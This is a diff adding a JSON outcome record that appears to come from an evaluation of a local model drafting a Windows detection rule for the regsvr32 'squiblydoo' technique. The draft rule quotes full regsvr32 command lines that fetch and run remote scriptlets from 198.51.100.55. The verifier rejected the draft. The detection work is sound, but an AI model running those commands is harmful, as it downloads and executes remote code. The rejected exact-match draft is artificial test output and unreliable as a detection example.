@@ -1,0 +1,172 @@
+{
+  "event_type": "FINAL_OUTCOME",
+  "campaign_id": "WP03_SIED_V1_BALANCED_PAIRED_KG_EVAL_V1",
+  "campaign_manifest_sha256": "55aed7051570aa40f0dedb1c6c42742f417b7feeadebe0bcaa78dd2202a7210f",
+  "local_request_id": "SIEDBAL-SYN_03_REGSVR32_SQUIBLYDOO-M3",
+  "source_planned_request_id": "SIEDBAL-SYN_03_REGSVR32_SQUIBLYDOO-M3",
+  "case_id": "syn_03_regsvr32_squiblydoo",
+  "arm": "M3",
+  "status": "VERIFICATION_REJECTED",
+  "done": true,
+  "done_reason": "stop",
+  "raw_detection_spec_candidate": {
+    "spec_version": "1.0",
+    "ticket_id": "syn_03_regsvr32_squiblydoo",
+    "evidence_bundle_id": "sied-bal-syn_03_regsvr32_squiblydoo-m3",
+    "title": "Regsvr32 Scriptlet Proxy Execution Detection",
+    "detection_objective": "Detect exploitation of Regsvr32 via scriptlet proxy execution.",
+    "attack_techniques": [],
+    "log_source": {
+      "category": "process_creation",
+      "product": "windows",
+      "service": null,
+      "dataset": null,
+      "source_evidence_ids": [
+        "tel-sied-syn03_gen_01",
+        "tel-sied-syn03_gen_02"
+      ]
+    },
+    "required_fields": [
+      "Image",
+      "CommandLine"
+    ],
+    "selection_conditions": [
+      {
+        "selection_id": "pred_b69c568cd9ee",
+        "field": "Image",
+        "operator": "equals",
+        "value": "C:\\Windows\\System32\\regsvr32.exe",
+        "evidence_ids": [
+          "tel-sied-syn03_gen_01"
+        ],
+        "rationale": "Materialized from grounded registry pred_b69c568cd9ee"
+      },
+      {
+        "selection_id": "pred_107c3736ce49",
+        "field": "CommandLine",
+        "operator": "equals",
+        "value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+        "evidence_ids": [
+          "tel-sied-syn03_gen_01"
+        ],
+        "rationale": "Materialized from grounded registry pred_107c3736ce49"
+      },
+      {
+        "selection_id": "pred_daa33c78c520",
+        "field": "Image",
+        "operator": "equals",
+        "value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+        "evidence_ids": [
+          "tel-sied-syn03_gen_02"
+        ],
+        "rationale": "Materialized from grounded registry pred_daa33c78c520"
+      },
+      {
+        "selection_id": "pred_ebf83d7f95db",
+        "field": "CommandLine",
+        "operator": "equals",
+        "value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+        "evidence_ids": [
+          "tel-sied-syn03_gen_02"
+        ],
+        "rationale": "Materialized from grounded registry pred_ebf83d7f95db"
+      }
+    ],
+    "filters": [],
+    "condition": "(pred_b69c568cd9ee and pred_107c3736ce49) or (pred_daa33c78c520 and pred_ebf83d7f95db)",
+    "rationale": "Observed incidents involve regsvr32.exe being invoked with command lines that download and execute remote scriptlets through scrobj.dll. The detection captures both 32\u2011bit and 64\u2011bit system32 variants of regsvr32.exe and the corresponding command lines.",
+    "evidence_ids": [
+      "tel-sied-syn03_gen_01",
+      "tel-sied-syn03_gen_02"
+    ],
+    "confidence": 0.0,
+    "model_confidence": 0.5,
+    "validated_confidence": 0.0,
+    "limitations": [],
+    "validation_status": "DRAFT",
+    "validation_messages": [],
+    "generated_at": null
+  },
+  "verification_result": {
+    "raw_selection_response": {
+      "title": "Regsvr32 Scriptlet Proxy Execution Detection",
+      "detection_objective": "Detect exploitation of Regsvr32 via scriptlet proxy execution.",
+      "log_source_category": null,
+      "log_source_product": null,
+      "selected_predicate_ids": [
+        "pred_b69c568cd9ee",
+        "pred_107c3736ce49",
+        "pred_daa33c78c520",
+        "pred_ebf83d7f95db"
+      ],
+      "condition": "(pred_b69c568cd9ee and pred_107c3736ce49) or (pred_daa33c78c520 and pred_ebf83d7f95db)",
+      "attack_techniques": [],
+      "rationale": "Observed incidents involve regsvr32.exe being invoked with command lines that download and execute remote scriptlets through scrobj.dll. The detection captures both 32\u2011bit and 64\u2011bit system32 variants of regsvr32.exe and the corresponding command lines.",
+      "model_confidence": 0.5,
+      "limitations": [],
+      "abstain": false
+    },
+    "materialization_errors": [],
+    "logsource_resolutions": [
+      {
+        "field": "log_source.category",
+        "before": null,
+        "after": "process_creation",
+        "evidence_source": [
+          "tel-sied-syn03_gen_01",
+          "tel-sied-syn03_gen_02"
+        ],
+        "resolution_policy": "deterministic_v1"
+      },
+      {
+        "field": "log_source.product",
+        "before": null,
+        "after": "windows",
+        "evidence_source": "ticket.platform/detection_context.platforms",
+        "resolution_policy": "deterministic_v1"
+      }
+    ],
+    "c0_accepted": false,
+    "c0_status": "INCOMPLETE_SUPPORT",
+    "c0_violations": [
+      {
+        "code": "UNVERIFIED_MULTI_SOURCE_OR_FILTERED_CONDITION",
+        "reason": "UNVERIFIED_MULTI_SOURCE_OR_FILTERED_CONDITION"
+      }
+    ],
+    "incident_applicable": false,
+    "spec_validator_status": "VERIFIED",
+    "spec_validator_messages": [],
+    "pysigma_validation": null
+  },
+  "verified_system_output": null,
+  "compiler_invoked": false,
+  "replay_effectiveness": "NOT_EVALUATED",
+  "telemetry": {
+    "http_status": 200,
+    "model": "gpt-oss:20b",
+    "model_digest": "f38aa0c53da5f8c49d08c43a99df24ff53167fe68e24664a7777288e7656fdfe",
+    "quantization": "MXFP4",
+    "runner": "llamacpp",
+    "observed_context_allocation": 16384,
+    "observed_vram_allocation": 0,
+    "done": true,
+    "done_reason": "stop",
+    "prompt_tokens": 3265,
+    "generated_tokens": 1131,
+    "load_duration_ns": 3687900,
+    "prompt_evaluation_duration_ns": 30523312000,
+    "generation_duration_ns": 113979334000,
+    "total_duration_ns": 144536663800,
+    "generation_tokens_per_second": 9.9229,
+    "wall_clock_seconds": 144.558,
+    "effective_decoding_config": {
+      "num_gpu": 0,
+      "num_ctx": 16384,
+      "num_predict": 8192,
+      "temperature": "NOT_AVAILABLE",
+      "reasoning_effort": "NOT_AVAILABLE"
+    }
+  },
+  "timestamp_utc": "2026-12-06T05:20:02.577055+00:00"
+}
